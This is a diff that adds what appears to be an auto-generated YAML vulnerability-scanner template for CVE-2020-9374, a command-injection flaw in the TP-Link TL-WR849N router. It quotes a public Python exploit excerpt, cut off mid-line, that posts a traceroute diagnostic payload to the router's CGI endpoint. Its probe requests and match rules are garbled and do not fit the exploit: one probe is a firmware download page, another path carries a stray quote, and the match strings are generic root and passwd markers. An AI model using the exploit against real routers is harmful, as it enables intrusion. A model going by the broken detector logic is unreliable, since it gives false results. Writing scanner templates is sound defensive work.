@@ -1,0 +1,117 @@
+Id:
+VulnIde: 'vuln-Tss-4620'
+Name: '（CVE-2020-9374）TP-Link TL-WR849N 远程命令执行漏洞'
+CVEId: 'CVE-2020-9374'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/br/support/download/tl-wr849n/#Firmware'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/cgi?1’'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】（CVE-2020-9374）TP-Link TL-WR849N 远程命令执行漏洞
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Ch1 id="740de78c"%3E（CVE-2020-9374）TP-Link TL-WR849N 远程命令执行漏洞%3C/h1%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="772e9434"%3E一、漏洞简介%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E在TP-Link TL-WR849N 0.9.1 4.16设备上，当攻击者将特定的外壳元字符发送到面板的traceroute功能时，可以利用诊断区域中的远程命令执行漏洞。%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="4cc3b3fb"%3E二、漏洞影响%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3ETP-Link TL-WR849N 0.9.1 4.16%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="82e09e90"%3E三、复现过程%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3E# Exploit Title: TP LINK TL-WR849N - Remote Code Execution
+  # Date: 2019-11-20
+  # Exploit Author: Elber Tavares
+  # Vendor Homepage: https://www.tp-link.com/
+  # Software Link: https://www.tp-link.com/br/support/download/tl-wr849n/#Firmware
+  # Version: TL-WR849N 0.9.1 4.16
+  # Tested on: linux, windows
+  # CVE : CVE-2020-9374
+  import requests
+  def output(headers,cookies):
+  url = ‘http://192.168.0.1/cgi?1’
+  data = ‘’
+  data += ‘[TRACEROUTE_DIAG#0,0,0,0,0,0#0,0,0,0,0,0]0,3\x0d\x0a’
+  data += ‘diagnosticsState\x0d\x0a’
+  data += ‘X_TP_HopSeq\x0d\x0a’
+  data += ‘X_TP_Result\x0d\x0a’
+  r = requests.post(url,data=data,headers=headers,cookies=cookies)
+  saida = r.text
+  filtro = saida.repl
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-5007）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=105007
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: （CVE-2020-9374）TP-Link TL-WR849N 远程命令执行漏洞
+    Description: |
+      【语料描述】（CVE-2020-9374）TP-Link TL-WR849N 远程命令执行漏洞
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Ch1 id="740de78c"%3E（CVE-2020-9374）TP-Link TL-WR849N 远程命令执行漏洞%3C/h1%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="772e9434"%3E一、漏洞简介%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E在TP-Link TL-WR849N 0.9.1 4.16设备上，当攻击者将特定的外壳元字符发送到面板的traceroute功能时，可以利用诊断区域中的远程命令执行漏洞。%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="4cc3b3fb"%3E二、漏洞影响%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3ETP-Link TL-WR849N 0.9.1 4.16%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="82e09e90"%3E三、复现过程%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3E# Exploit Title: TP LINK TL-WR849N - Remote Code Execution
+      # Date: 2019-11-20
+      # Exploit Author: Elber Tavares
+      # Vendor Homepage: https://www.tp-link.com/
+      # Software Link: https://www.tp-link.com/br/support/download/tl-wr849n/#Firmware
+      # Version: TL-WR849N 0.9.1 4.16
+      # Tested on: linux, windows
+      # CVE : CVE-2020-9374
+      import requests
+      def output(headers,cookies):
+      url = ‘http://192.168.0.1/cgi?1’
+      data = ‘’
+      data += ‘[TRACEROUTE_DIAG#0,0,0,0,0,0#0,0,0,0,0,0]0,3\x0d\x0a’
+      data += ‘diagnosticsState\x0d\x0a’
+      data += ‘X_TP_HopSeq\x0d\x0a’
+      data += ‘X_TP_Result\x0d\x0a’
+      r = requests.post(url,data=data,headers=headers,cookies=cookies)
+      saida = r.text
+      filtro = saida.repl
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-5007）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-5007)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-5007). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
